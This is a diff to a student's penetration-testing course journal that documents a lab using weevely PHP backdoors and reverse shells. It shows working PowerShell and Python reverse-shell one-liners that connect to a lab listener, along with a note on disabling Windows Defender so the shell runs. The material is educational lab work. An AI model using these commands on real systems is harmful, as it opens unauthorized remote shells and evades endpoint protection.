@@ -3,14 +3,14 @@
 For this week there were two labs one used the program `weevely` which is installed on kali linux by default to allow an encrypted shell to be placed on the target so it is harder for the target to detect what the pentester is doing. The other part of this week's lab was working with different types of reverse shells. 
 
 - [Weevely Lab](https://github.com/ecrawford-0/tech-journal/wiki/SEC-335-Week-8#weevely-lab)
-  - [Using simple backdoor]()
-  - [Improving with Weevely]()
-  - [Reflection]()
-- [Reverse Shells]()
-  - [Bash reverse shell]()
-  - [Windows Powershell shell]()
-  - [Python reverse shell]() 
-  - [Reflection]()
+  - [Using simple backdoor](https://github.com/ecrawford-0/tech-journal/wiki/SEC-335-Week-8/#using-the-simple-backdoor)
+  - [Improving with Weevely](https://github.com/ecrawford-0/tech-journal/wiki/SEC-335-Week-8/#improving-with-weevely)
+  - [Reflection](https://github.com/ecrawford-0/tech-journal/wiki/SEC-335-Week-8/#reflection)
+- [Reverse Shells](https://github.com/ecrawford-0/tech-journal/wiki/SEC-335-Week-8/#reverse-shells)
+  - [Bash reverse shell](https://github.com/ecrawford-0/tech-journal/wiki/SEC-335-Week-8/#bash-reverse-shell)
+  - [Windows Powershell shell](https://github.com/ecrawford-0/tech-journal/wiki/SEC-335-Week-8/#windows-powershell-shell)
+  - [Python reverse shell](https://github.com/ecrawford-0/tech-journal/wiki/SEC-335-Week-8/#python-reverse-shell) 
+  - [Reflection](https://github.com/ecrawford-0/tech-journal/wiki/SEC-335-Week-8/#reflection-1)
 
 # Weevely Lab 
 For the weevely lab weevely is used to obfuscate a php shell on a target and run commands.
@@ -106,7 +106,7 @@ Then this allowed the kali machine to input commands to the pippin target.
 
 ## Windows Powershell shell
 
-Next a windows shell was executed using a powershell script. Below is the script
+Next a windows shell was executed using a powershell script on the windows target machine. Below is the script
 
 ```
 powershell -c "$client = New-Object System.Net.Sockets.TCPClient('10.0.17.159',4449); $stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0}; 
@@ -118,7 +118,7 @@ When the command tries to execute Windows Defender will catch this and prevent t
 
 ![windows-script-fail](https://user-images.githubusercontent.com/61421800/139462916-1f781b82-e2bc-45a1-b5ab-b284fa9cea4d.PNG)
 
-Windows Defender can be disabled on the windows machine 
+To run the script Windows Defender needs to be disabled on the windows machine 
 
 ![turn-off-defender](https://user-images.githubusercontent.com/61421800/139463251-60428ea8-0aa5-4fe0-9404-dbf92a9e5e55.PNG)
 
@@ -126,9 +126,9 @@ Now when re-running the script it will function and allow the kali machine to co
 
 ![3](https://user-images.githubusercontent.com/61421800/139463499-724a4bb9-21bd-445f-afa6-731ebfbbe8e7.PNG)
 
-
 ## Python reverse shell
-script taken from here: [https://highon.coffee/blog/reverse-shell-cheat-sheet/]() 
+Next a python script can be run on a system to create a reverse shell.
+script taken from [here](https://highon.coffee/blog/reverse-shell-cheat-sheet/) 
 The python script was as follows 
 ```
 python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("10.0.17.159",4449));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2);p=subprocess.call(["/bin/sh","-i"]);'
@@ -136,3 +136,5 @@ python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SO
 ![4](https://user-images.githubusercontent.com/61421800/139465194-827bf9e6-a666-46cc-89ce-523d50a7d2ae.PNG)
 
 ## Reflection
+
+For this section it was also fairly straight forward. Even finding a reverse shell on the internet from the last week I tried to get a reverse shell on pippin but I didn't know what I was doing exactly so it didn't work, but as I went through this lab I knew more of what I needed to do. Plus I already knew where to look for possible scripts for a reverse script. Also windows was not very difficult as it was easy to turn off windows defender.    
